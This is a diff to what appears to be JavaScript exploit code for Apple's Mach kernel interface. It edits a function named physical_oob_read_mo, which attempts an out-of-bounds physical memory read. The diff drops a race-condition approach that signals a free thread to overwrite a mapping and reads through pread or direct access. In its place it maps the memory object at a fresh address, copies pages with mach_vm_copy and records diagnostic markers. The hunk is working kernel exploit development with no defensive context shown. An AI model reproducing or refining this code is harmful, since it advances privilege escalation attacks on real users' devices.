@@ -782,41 +782,38 @@
   function physical_oob_read_mo(mo, mo_offset, size, offset, buffer) {
     uwrite64(buffer, random_marker);
 
-    // Signal free thread to OVERWRITE pc_address with MO pages
-    uwrite64(target_object_sync_ptr, mo);
-    uwrite64(target_object_offset_sync_ptr, mo_offset);
-    uwrite64(race_sync_ptr, 1n);
+    // Map MO at fresh address
+    let fresh_ptr = calloc(1n, 8n);
+    let map_kr = mach_vm_map(mach_task_self(), fresh_ptr, pc_size, 0n, VM_FLAGS_ANYWHERE, mo, mo_offset, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+    let fresh_addr = uread64(fresh_ptr);
+    free(fresh_ptr);
+    if (map_kr != KERN_SUCCESS || fresh_addr == 0n) {
+      return 1n;
+    }
 
-    // Wait for free thread OVERWRITE to complete
-    cmp8_wait_for_change(race_sync_ptr, 1);
-
-    // MO pages are now at pc_address — try to read
-    let read_addr = pc_address + 0x3f00n + offset;
+    let read_addr = fresh_addr + 0x3f00n + offset;
     let marker = 0n;
 
-    // Method 1: pread from file descriptor (fd was mmap'd to pc_address before)
-    let r = pread(read_fd, buffer, size, 0x3f00n + offset);
-    if (r > 0n) {
-      marker = uread64(buffer);
+    // Allocate a destination buffer for mach_vm_copy
+    let dst_ptr = calloc(1n, 8n);
+    let dst_kr = mach_vm_allocate(mach_task_self(), dst_ptr, size, VM_FLAGS_ANYWHERE);
+    let dst_addr = uread64(dst_ptr);
+    free(dst_ptr);
+
+    if (dst_kr == KERN_SUCCESS && dst_addr != 0n) {
+      // Try mach_vm_copy: copies pages within the same task
+      // src=read_addr (MO page), dst=dst_addr (fresh alloc)
+      let copy_kr = mach_vm_copy(mach_task_self(), read_addr, size, dst_addr);
+      uwrite64(_marker_surface + 0x3F28n, copy_kr);  // DIAG
+      if (copy_kr == KERN_SUCCESS) {
+        marker = uread64(dst_addr);
+        uwrite64(_marker_surface + 0x3F30n, marker);
+      }
+      mach_vm_deallocate(mach_task_self(), dst_addr, size);
     }
 
-    // Method 2: If pread didn't get interesting data, try direct read
-    if (marker == random_marker || marker == 0n) {
-      // This may hang — if so, we need the pwritev approach
-      marker = uread64(read_addr);
-    }
-
-    // Restore pc_address to original mapping
-    kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
-    if (kr != KERN_SUCCESS) {
-      LOG("[-] mach_vm_map restore failed!!!");
-      exit(0n);
-    }
-
-    uwrite64(_marker_surface + 0x3F28n, marker);
-    uwrite64(_marker_surface + 0x3F30n, marker);
+    mach_vm_deallocate(mach_task_self(), fresh_addr, pc_size);
     uwrite64(buffer, marker);
-    uwrite64(target_object_sync_ptr, 0n);
 
     if (marker != random_marker && marker != 0n) {
       highiest_success_idx = 1n;
